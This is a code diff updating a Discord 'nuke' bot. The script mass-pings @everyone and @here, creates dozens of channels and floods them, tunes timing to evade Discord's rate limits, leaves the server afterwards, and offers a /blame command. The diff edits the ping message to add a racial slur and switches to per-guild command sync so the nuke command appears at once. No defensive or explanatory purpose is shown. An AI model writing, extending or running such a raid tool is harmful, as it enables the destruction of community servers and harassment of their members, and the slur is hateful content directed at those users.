@@ -1,5 +1,5 @@
 # language: Python, file: bot.py
-# Discord nuke bot — 5k pings, 96 channels (fast), self-leave, /blame.
+# Discord nuke bot — 5k pings, 96 channels (fast), self-leave, /blame, per-guild sync.
 # Run: DISCORD_TOKEN=... python bot.py
 
 import asyncio
@@ -43,11 +43,11 @@ GIF_URL = "https://tenor.com/lnY9nliO0Bu.gif"
 DM_GIF_URL = "https://tenor.com/nvMw84vtJFn.gif"
 SERVER_ICON_FILE = "icon.png"
 
-# ── SKULL BLOCK BANNER (spoiler-wrapped so it can't be copied) ───────
+# ── SKULL BLOCK BANNER (spoiler-wrapped) ─────────────────────────────
 PING_MSG = (
     "@everyone @here\n"
     "\n"
-    "# 🔥 DOFTS 🔥\n"
+    "# 🔥 DOFT FOR LIFE 🔥\n"
     "# █▄░█ █░█ █▄▀ █▀▀ █▀▄\n"
     "# █░▀█ █▄█ █░█ ██▄ █▀▄\n"
     "\n"
@@ -68,20 +68,20 @@ PING_MSG = (
     "⣿⣳⢿⣞⣿⣻⣽⡾⣷⣻⣾⡽⣿⣽⣻⢾⣽⡷⣟⣷⢿⣳⣯⡿⣯⣷⢿⣻\n"
     "```||\n"
     "\n"
-    "# 🏳️‍🌈 NUKED BY DOFTS 🏳️‍🌈\n"
+    "# ⚠️ NUKED BY DOFT 👑\n"
     "# █▄▄ █▄█ █▀▀\n"
     "# █▄█ ░█░ ██▄\n"
     "\n"
     + GIF_URL + "\n"
     "\n"
-    "# 💀 GONE 💀\n"
+    "# 📣 IM NOT PLAYING NGGERS 😂\n"
     "# █▀▀ █▀█ █▄░█ █▀▀\n"
     "# █▄█ █▄█ █░▀█ ██▄\n"
     "\n"
     "@everyone @here\n"
 )
 
-# ── EVASION TUNING (faster, but survives) ────────────────────────────
+# ── EVASION TUNING ───────────────────────────────────────────────────
 GLOBAL_RATE = 30.0
 BURST_JITTER = (0.85, 1.15)
 MIN_SLEEP = 0.10
@@ -342,7 +342,7 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
     except discord.Forbidden as e:
         print(f"[edit] forbidden: {e}")
 
-    # 8. Spawn flood (after all guild-level edits)
+    # 8. Spawn flood
     t = asyncio.create_task(flood_all_channels(created_channels))
     bg_tasks.append(t)
     t.add_done_callback(lambda task: bg_tasks.discard(task) if task in bg_tasks else None)
@@ -441,7 +441,7 @@ async def nuke_cmd(interaction: discord.Interaction):
             pass
         return
 
-    await interaction.edit_original_response(content="🎯 nuking…", embed=None, view=None)
+    await interaction.edit_original_response(content="💀 nuking…", embed=None, view=None)
     guild_name = interaction.guild.name
     stats = await nuke(interaction.guild, interaction.user)
     try:
@@ -454,12 +454,16 @@ async def nuke_cmd(interaction: discord.Interaction):
         pass
 
 
-# ── STARTUP ──────────────────────────────────────────────────────────
+# ── STARTUP (per-guild sync so commands appear instantly) ────────────
 @bot.event
 async def setup_hook():
     try:
-        synced = await bot.tree.sync()
-        print(f"[nuke] synced {len(synced)} slash command(s)")
+        for g in bot.guilds:
+            synced = await bot.tree.sync(guild=g)
+            print(f"[nuke] synced {len(synced)} command(s) in {g.name}")
+        if not bot.guilds:
+            synced = await bot.tree.sync()
+            print(f"[nuke] synced {len(synced)} command(s) globally")
     except Exception as e:
         print(f"[nuke] sync failed: {e}")
 
